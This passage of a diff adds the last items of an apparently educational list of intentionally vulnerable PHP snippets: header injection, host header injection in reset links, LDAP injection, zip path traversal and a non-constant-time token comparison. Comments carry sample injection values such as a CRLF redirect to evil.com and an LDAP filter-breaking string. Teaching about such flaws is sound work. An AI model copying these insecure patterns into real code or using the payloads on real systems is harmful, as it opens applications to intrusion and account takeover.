+    <?php
+    $customHeaderValue = $_GET['header_val']; // e.g. "value\r\nLocation: [http://evil.com](http://evil.com)"
+    header("X-Custom-Header: " . $customHeaderValue);
+    // Can lead to response splitting, XSS, etc.
+    ?>
+    ```
+97. **Host Header Injection (e.g., in password reset links)**
+    ```php
+    <?php
+    $resetLink = "https://" . $_SERVER['HTTP_HOST'] . "/reset.php?token=123";
+    // If HTTP_HOST is controlled by attacker, they can craft the reset link.
+    // mail($userEmail, "Password Reset", "Click here: " . $resetLink);
+    echo "Reset link: " . $resetLink;
+    ?>
+    ```
+98. **LDAP Injection**
+    ```php
+    <?php
+    $username = $_POST['user'];
+    $password = $_POST['pass'];
+    $ds = ldap_connect("ldap.example.com");
+    // Vulnerable: $username directly in LDAP filter string
+    $filter = "(uid=" . $username . ")";
+    $search = ldap_search($ds, "ou=users,dc=example,dc=com", $filter);
+    // If $username is "*)(uid=*))(|(uid=*", it can change the query
+    ?>
+    ```
+99. **Insecure `unzip` operation (Path Traversal / Arbitrary Write)**
+    ```php
+    <?php
+    if (isset($_FILES['zipfile'])) {
+        $zip = new ZipArchive;
+        $res = $zip->open($_FILES['zipfile']['tmp_name']);
+        if ($res === TRUE) {
+            // No sanitization of filenames inside zip
+            $zip->extractTo('uploads/'); // If zip contains ../../etc/passwd
+            $zip->close();
+            echo 'Zip extracted.';
+        }
+    }
+    ?>
+    ```
+100. **Timing Attack on string comparison**
+    ```php
+    <?php
+    $secretToken = "S0m3S3cr3tT0k3nValue";
+    $userToken = $_GET['token'];
+
+    // Vulnerable comparison: exits early, execution time depends on how many leading chars match
+    function insecure_compare($a, $b) {
+        if (strlen($a) !== strlen($b)) return false;
+        for ($i = 0; $i < strlen($a); $i++) {
+            if ($a[$i] !== $b[$i]) {
+                return false;
+            }
+        }
+        return true;
+    }
+
+    if (insecure_compare($userToken, $secretToken)) {
+        echo "Access granted.";
+    } else {
+        echo "Access denied.";
+    }
+    // Should use hash_equals() for constant-time comparison
+    ?>
+    ```
+
+---
+
+Remember, this list is for **educational purposes only**. Always write secure code and use appropriate sanitization, validation, and security best practices.
+
